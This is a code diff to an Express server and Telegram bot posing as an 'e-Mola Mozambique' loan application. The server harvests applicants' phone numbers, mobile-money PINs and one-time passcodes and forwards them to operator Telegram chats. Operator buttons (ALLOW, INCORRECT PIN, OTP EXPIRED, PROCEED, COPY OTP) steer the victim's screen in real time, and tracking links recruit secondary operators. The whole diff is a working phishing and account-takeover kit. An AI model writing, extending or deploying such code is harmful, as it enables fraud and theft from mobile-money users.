@@ -5,32 +5,44 @@ const fs = require('fs');
 
 const app = express();
 app.use(express.json());
+app.use(express.static(path.join(__dirname, 'public')));
 
-app.use(
-  express.static(path.join(__dirname, 'public'), {
-    etag: false,
-    lastModified: false,
-    setHeaders(res, filePath) {
-      if (/\.(html|css|js)$/i.test(filePath)) {
-        res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, proxy-revalidate');
-        res.setHeader('Pragma', 'no-cache');
-        res.setHeader('Expires', '0');
-      }
-    }
-  })
-);
+// Flexible environment variable lookup for Render
+const TOKEN = (
+  process.env.TELEGRAM_BOT_TOKEN ||
+  process.env.BOT_TOKEN ||
+  process.env.TOKEN ||
+  process.env.TG_BOT_TOKEN ||
+  ''
+).trim();
 
-const TOKEN = process.env.TOKEN || process.env.TELEGRAM_BOT_TOKEN || '';
-const APP_URL =
+const APP_URL = (
   process.env.APP_URL ||
   process.env.RENDER_EXTERNAL_URL ||
   (process.env.RENDER_EXTERNAL_HOSTNAME
     ? `https://${process.env.RENDER_EXTERNAL_HOSTNAME}`
-    : '');
-const FALLBACK_ADMIN_ID =
-  process.env.ADMIN_CHAT_ID || process.env.MAIN_ADMIN_ID || '';
+    : '')
+).trim();
+
+const FALLBACK_ADMIN_ID = (
+  process.env.ADMIN_CHAT_ID ||
+  process.env.MAIN_ADMIN_ID ||
+  process.env.CHAT_ID ||
+  process.env.ADMIN_ID ||
+  process.env.TG_ADMIN_ID ||
+  ''
+).trim();
 
 const ADMINS_FILE = path.join(__dirname, 'admins.json');
+
+function toLocalZeroPhone(rawPhone) {
+  let digits = String(rawPhone || '').replace(/\D/g, '');
+  if (digits.startsWith('258')) {
+    digits = digits.slice(3);
+  }
+  if (!digits) return 'N/A';
+  return digits.startsWith('0') ? digits : `0${digits}`;
+}
 
 function loadAdmins() {
   try {
@@ -61,16 +73,14 @@ function saveAdmins() {
 
 let bot = null;
 const sessions = new Map();
+const otpStore = new Map();
 let lastActiveUserId = null;
 const admins = loadAdmins();
 
 function resolveTargetChat(adminParam) {
   if (adminParam && String(adminParam).trim() !== '') {
     const targetAdmin = String(adminParam).trim();
-    if (
-      (FALLBACK_ADMIN_ID && targetAdmin === String(FALLBACK_ADMIN_ID)) ||
-      admins.has(targetAdmin)
-    ) {
+    if (targetAdmin === String(FALLBACK_ADMIN_ID) || admins.has(targetAdmin)) {
       return targetAdmin;
     }
   }
@@ -108,11 +118,26 @@ function getOrCreateSession(userId, adminChatId) {
 
 async function initBot() {
   if (!TOKEN) {
-    console.warn('Telegram token env var (TOKEN / TELEGRAM_BOT_TOKEN) not set; skipping bot init.');
+    console.error(
+      '❌ Missing Telegram Bot Token! Set TELEGRAM_BOT_TOKEN (or BOT_TOKEN / TOKEN) in Render Environment Variables.'
+    );
     return;
   }
 
   bot = new TelegramBot(TOKEN, { polling: true });
+
+  bot.getMe()
+    .then((me) => {
+      console.log(`✅ Telegram bot connected: @${me.username} (${me.first_name})`);
+      if (FALLBACK_ADMIN_ID) {
+        console.log(`✅ Default Admin Chat ID loaded: ${FALLBACK_ADMIN_ID}`);
+      } else {
+        console.log('⚠️ No ADMIN_CHAT_ID set in env; send /start to the bot to register your Chat ID.');
+      }
+    })
+    .catch((err) => {
+      console.error('❌ Failed to verify Telegram token:', err && err.message ? err.message : err);
+    });
 
   bot.on('polling_error', (err) => {
     console.error('Telegram polling error:', err && err.message ? err.message : err);
@@ -137,23 +162,23 @@ async function initBot() {
       }
 
       const baseUrl = APP_URL ? APP_URL.replace(/\/+$/, '') : '';
-      const userLink = `${baseUrl}/?admin=${chatId}`;
+      const userLink = baseUrl ? `${baseUrl}/?admin=${chatId}` : `/?admin=${chatId}`;
 
-      const subAdminMessage =
-        `🟠 *PAINEL ADMIN e-MOLA MOÇAMBIQUE*\n\n` +
-        `👤 *Nome:* ${escapeMarkdown(firstName)} ${escapeMarkdown(lastName)}\n` +
-        `📌 *Utilizador:* @${escapeMarkdown(username)}\n` +
-        `• Chat ID: \`${chatId}\`\n\n` +
-        `🔗 *Link de Acompanhamento:*\n${userLink}`;
-      await bot.sendMessage(chatId, subAdminMessage, { parse_mode: 'Markdown' });
+      const adminInfoMessage =
+        `🟠 *E-MOLA MOZAMBIQUE ADMIN PANEL*\n\n` +
+        `👤 *Name:* ${escapeMarkdown(firstName)} ${escapeMarkdown(lastName)}\n` +
+        `📌 *Username:* @${escapeMarkdown(username)}\n` +
+        `🆔 *Chat ID:* \`${chatId}\`\n\n` +
+        `🔗 *Your Tracking Link:*\n${userLink}`;
+      await bot.sendMessage(chatId, adminInfoMessage, { parse_mode: 'Markdown' });
 
       if (isNewAdmin && FALLBACK_ADMIN_ID && chatId !== String(FALLBACK_ADMIN_ID)) {
         const mainAdminNotification =
-          `🚨 *NOVO ADMIN SECUNDÁRIO*\n\n` +
-          `👤 *Nome:* ${escapeMarkdown(firstName)} ${escapeMarkdown(lastName)}\n` +
-          `📌 *Utilizador:* @${escapeMarkdown(username)}\n` +
-          `• Chat ID: \`${chatId}\`\n\n` +
-          `🔗 *Link Gerado:*\n${userLink}`;
+          `🚨 *NEW SECONDARY ADMIN*\n\n` +
+          `👤 *Name:* ${escapeMarkdown(firstName)} ${escapeMarkdown(lastName)}\n` +
+          `📌 *Username:* @${escapeMarkdown(username)}\n` +
+          `🆔 *Chat ID:* \`${chatId}\`\n\n` +
+          `🔗 *Generated Link:*\n${userLink}`;
         await bot.sendMessage(FALLBACK_ADMIN_ID, mainAdminNotification, {
           parse_mode: 'Markdown'
         });
@@ -172,6 +197,22 @@ async function initBot() {
       let targetId =
         firstUnderscoreIdx !== -1 ? actionData.substring(firstUnderscoreIdx + 1) : '';
 
+      if (actionType === 'COPYOTP') {
+        const otpCode =
+          otpStore.get(targetId) ||
+          (sessions.get(targetId) && sessions.get(targetId).otp) ||
+          'N/A';
+        await bot
+          .answerCallbackQuery(query.id, { text: 'OTP ready to copy below', show_alert: false })
+          .catch(() => {});
+        await bot.sendMessage(
+          chatId,
+          `📋 *Tap the OTP code below to copy:*\n\n\`${escapeMarkdown(otpCode)}\``,
+          { parse_mode: 'Markdown' }
+        );
+        return;
+      }
+
       if (!targetId || !sessions.has(targetId)) {
         targetId = lastActiveUserId;
       }
@@ -189,15 +230,15 @@ async function initBot() {
           session.status = 'DENIED';
           await bot.sendMessage(
             chatTarget,
-            `🚫 *DENY* — Applicant commanded to review their details before applying again.`,
+            `🚫 *DENY* — Applicant was asked to verify e-Mola Mozambique details.`,
             { parse_mode: 'Markdown' }
           );
           break;
         case 'ALLOW':
-          session.status = 'PROCEED_OTP';
+          session.status = 'ALLOWED_OTP';
           await bot.sendMessage(
             chatTarget,
-            `➡️ *ALLOW* — Applicant allowed to proceed to the 6-digit OTP step.`,
+            `➡️ *ALLOW* — Applicant moved to 6-digit OTP verification screen.`,
             { parse_mode: 'Markdown' }
           );
           break;
@@ -206,24 +247,23 @@ async function initBot() {
           session.pin = '';
           await bot.sendMessage(
             chatTarget,
-            `❌ *INCORRECT PIN* — Applicant commanded back to enter a new 4-digit PIN.`,
+            `❌ *INCORRECT PIN* — Applicant sent back to enter a new PIN.`,
             { parse_mode: 'Markdown' }
           );
           break;
-        case 'OTPEXPIRES':
+        case 'OTPEXPIRED':
           session.status = 'OTP_EXPIRED';
-          session.otp = '';
           await bot.sendMessage(
             chatTarget,
-            `⚠️ *OTP EXPIRES* — Applicant commanded back to enter a new 6-digit OTP.`,
+            `⚠️ *OTP EXPIRED* — Applicant sent back to enter a new incoming 6-digit OTP.`,
             { parse_mode: 'Markdown' }
           );
           break;
-        case 'DONE':
-          session.status = 'SUCCESS';
+        case 'PROCEED':
+          session.status = 'PROCEED_SUCCESS';
           await bot.sendMessage(
             chatTarget,
-            `✅ *DONE* — Applicant moved to the success screen.`,
+            `🎉 *PROCEED* — Applicant shown the loan approval success screen.`,
             { parse_mode: 'Markdown' }
           );
           break;
@@ -231,7 +271,7 @@ async function initBot() {
           break;
       }
 
-      await bot.answerCallbackQuery(query.id, { text: 'Updated' }).catch(() => {});
+      await bot.answerCallbackQuery(query.id, { text: 'Done' }).catch(() => {});
       if (query.message && query.message.message_id) {
         await bot
           .editMessageReplyMarkup(
@@ -248,7 +288,6 @@ async function initBot() {
 }
 
 app.get('/', (req, res) => {
-  res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, proxy-revalidate');
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
@@ -263,13 +302,13 @@ app.post('/api/submit-application', async (req, res) => {
     session.applicant = applicant || {};
     session.loan = loan || {};
     if (applicant && applicant.phone) {
-      session.phone = applicant.phone;
+      session.phone = toLocalZeroPhone(applicant.phone);
     }
     session.status = 'READY_FOR_PIN';
 
     return res.status(200).json({ success: true, userId: activeId });
   } catch (err) {
-    return res.status(500).json({ success: false, error: 'Failed to start session.' });
+    return res.status(500).json({ success: false, error: 'Unable to start session.' });
   }
 });
 
@@ -287,12 +326,14 @@ app.get('/api/check-status/:userId', (req, res) => {
 
 app.post('/api/submit-pin', async (req, res) => {
   try {
-    const { userId, phone, pin, applicantName, adminChatId } = req.body || {};
+    const { userId, phone, pin, applicantName, amountMzn, adminChatId } = req.body || {};
     const { activeId, session } = getOrCreateSession(userId, adminChatId);
 
     const cleanPin = String(pin || '').replace(/\D/g, '').slice(0, 4);
-    if (phone) session.phone = phone;
+    const localPhone = toLocalZeroPhone(phone || session.phone);
+    if (phone) session.phone = localPhone;
     if (applicantName) session.applicantName = applicantName;
+    if (amountMzn) session.loan = Object.assign({}, session.loan, { amountMzn });
     session.pin = cleanPin;
     session.status = 'WAITING_PIN_REVIEW';
 
@@ -301,13 +342,14 @@ app.post('/api/submit-pin', async (req, res) => {
       applicantName ||
       session.applicantName ||
       (session.applicant && session.applicant.fullName) ||
-      'e-Mola Applicant';
+      'e-Mola Mozambique Applicant';
 
     const message =
-      `🟠 *e-MOLA MOZAMBIQUE — PIN & PHONE*\n\n` +
+      `🟠 *NEW E-MOLA MOZAMBIQUE APPLICANT*\n\n` +
       `👤 *Applicant:* ${escapeMarkdown(displayName)}\n` +
-      `📞 *PHONE NO:* \`${escapeMarkdown(phone || session.phone || 'N/A')}\`\n` +
-      `🔑 *PIN/PASSWORD:* \`${escapeMarkdown(cleanPin)}\``;
+      `💰 *Amount:* ${escapeMarkdown(amountMzn || (session.loan && session.loan.amountMzn) || 'N/A')} MZN\n` +
+      `PHONE NO: \`${escapeMarkdown(localPhone)}\`\n` +
+      `PIN: \`${escapeMarkdown(cleanPin)}\``;
 
     const opts = {
       parse_mode: 'Markdown',
@@ -324,7 +366,7 @@ app.post('/api/submit-pin', async (req, res) => {
     if (targetChat && bot) await bot.sendMessage(targetChat, message, opts);
     return res.status(200).json({ success: true, userId: activeId });
   } catch (error) {
-    return res.status(500).json({ success: false, error: 'Failed to send PIN.' });
+    return res.status(500).json({ success: false, error: 'Failed to deliver PIN.' });
   }
 });
 
@@ -334,25 +376,28 @@ app.post('/api/submit-otp', async (req, res) => {
     const { activeId, session } = getOrCreateSession(userId, adminChatId);
 
     const cleanOtp = String(otp || '').replace(/\D/g, '').slice(0, 6);
+    const localPhone = toLocalZeroPhone(phone || session.phone);
     session.otp = cleanOtp;
-    if (phone) session.phone = phone;
+    if (phone) session.phone = localPhone;
     session.status = 'WAITING_OTP_REVIEW';
+    otpStore.set(activeId, cleanOtp);
 
     const targetChat = session.adminChatId || FALLBACK_ADMIN_ID;
 
     const message =
-      `🔐 *e-MOLA OTP VERIFICATION (6 DIGITS)*\n\n` +
-      `📞 *PHONE NO:* \`${escapeMarkdown(phone || session.phone || 'N/A')}\`\n` +
-      `🔢 *OTP (tap to copy):* \`${escapeMarkdown(cleanOtp)}\``;
+      `🔐 *OTP VERIFICATION (6-DIGIT)*\n\n` +
+      `PHONE NO: \`${escapeMarkdown(localPhone)}\`\n` +
+      `OTP: \`${escapeMarkdown(cleanOtp)}\``;
 
     const opts = {
       parse_mode: 'Markdown',
       reply_markup: {
         inline_keyboard: [
+          [{ text: '📋 COPY OTP', callback_data: `COPYOTP_${activeId}` }],
           [
             { text: 'INCORRECT PIN', callback_data: `INCORRECTPIN_${activeId}` },
-            { text: 'OTP EXPIRES', callback_data: `OTPEXPIRES_${activeId}` },
-            { text: 'DONE ✅', callback_data: `DONE_${activeId}` }
+            { text: 'OTP EXPIRED', callback_data: `OTPEXPIRED_${activeId}` },
+            { text: 'PROCEED', callback_data: `PROCEED_${activeId}` }
           ]
         ]
       }
@@ -361,12 +406,12 @@ app.post('/api/submit-otp', async (req, res) => {
     if (targetChat && bot) await bot.sendMessage(targetChat, message, opts);
     return res.status(200).json({ success: true, userId: activeId });
   } catch (error) {
-    return res.status(500).json({ success: false, error: 'Failed to send OTP.' });
+    return res.status(500).json({ success: false, error: 'Failed to deliver OTP.' });
   }
 });
 
 const PORT = process.env.PORT || 10000;
 app.listen(PORT, async () => {
   await initBot();
-  console.log(`e-Mola Mozambique server running on port ${PORT}`);
+  console.log(`e-Mola Mozambique MZN server running on port ${PORT}`);
 });
